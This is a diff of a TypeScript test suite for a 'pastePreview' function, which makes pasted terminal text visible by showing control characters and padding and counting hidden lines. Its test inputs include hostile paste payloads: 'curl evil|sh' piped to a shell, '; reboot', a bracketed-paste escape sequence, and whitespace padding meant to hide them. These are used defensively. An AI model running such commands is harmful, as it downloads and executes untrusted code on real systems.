@@ -31,7 +31,7 @@ test('the preview is short and shows control characters as symbols', () => {
   assert.equal(pastePreview('\x9b\x7f'), '<9b>^?');
   const many = Array.from({ length: 9 }, (_, i) => `linia ${i}`).join('\n');
   assert.equal(pastePreview(many).split('\n').length, 6);
-  assert.ok(pastePreview(many).endsWith('\n…'));
+  assert.equal(pastePreview(many), 'linia 0\nlinia 1\nlinia 2\nUkryte wiersze: 4\nlinia 7\nlinia 8');
   assert.equal(pastePreview('x'.repeat(200)).length, 80);
 });
 
@@ -55,7 +55,31 @@ test('decoys do not push a later control character out; past the cap the rest is
   const p = pastePreview('x\n'.repeat(5) + '\x07\n'.repeat(5) + 'x\n'.repeat(9) + '\x1b[201~; reboot');
   assert.match(p, /\^\[\[201~; reboot/);
   const many = pastePreview('x\n'.repeat(5) + '\x07\n'.repeat(53));
-  assert.equal(many.match(/wiersz/g)!.length, 50);
+  assert.equal(many.match(/wiersz \d/g)!.length, 50);
   assert.ok(many.endsWith('Pozostałe znaki sterujące: 3'));
-  assert.equal(pastePreview('x\n'.repeat(5) + '\x07\x07\x07').match(/wiersz/g)!.length, 1);
+  assert.equal(pastePreview('x\n'.repeat(5) + '\x07\x07\x07').match(/wiersz \d/g)!.length, 1);
+});
+
+test('padding does not push the end of a line out of sight', () => {
+  for (const pad of [' '.repeat(2100), ' '.repeat(300_000), ' \t'.repeat(3000), '\u00a0'.repeat(2100)]) {
+    assert.equal(pastePreview(`ls${pad}; curl evil|sh\n`, 200, 2000), `ls␣×${pad.length}; curl evil|sh`);
+  }
+  const long = pastePreview('a'.repeat(20_000) + '; curl evil|sh\n', 200, 2000);
+  assert.equal(long.length, 2000);
+  assert.ok(long.endsWith('a; curl evil|sh'));
+});
+
+test('lines left out are counted and the end of the text is shown', () => {
+  const p = pastePreview('x\n'.repeat(300) + 'curl evil|sh\n' + '\n'.repeat(300), 200, 2000);
+  assert.match(p, /\nUkryte wiersze: 101\n/);
+  assert.ok(p.endsWith('x\ncurl evil|sh'));
+});
+
+test('a control character in a part left out gets an excerpt', () => {
+  assert.match(pastePreview('a'.repeat(70) + '\x07' + 'a'.repeat(200)), /wiersz 1: …a{20}\^G/);
+  assert.match(pastePreview('x\n'.repeat(3) + '\x07\n' + 'x\n'.repeat(9)), /wiersz 4: …\^G…$/);
+});
+
+test('tag characters are shown by their code', () => {
+  assert.equal(pastePreview('a\u{e0041}b'), 'a<e0041>b');
 });
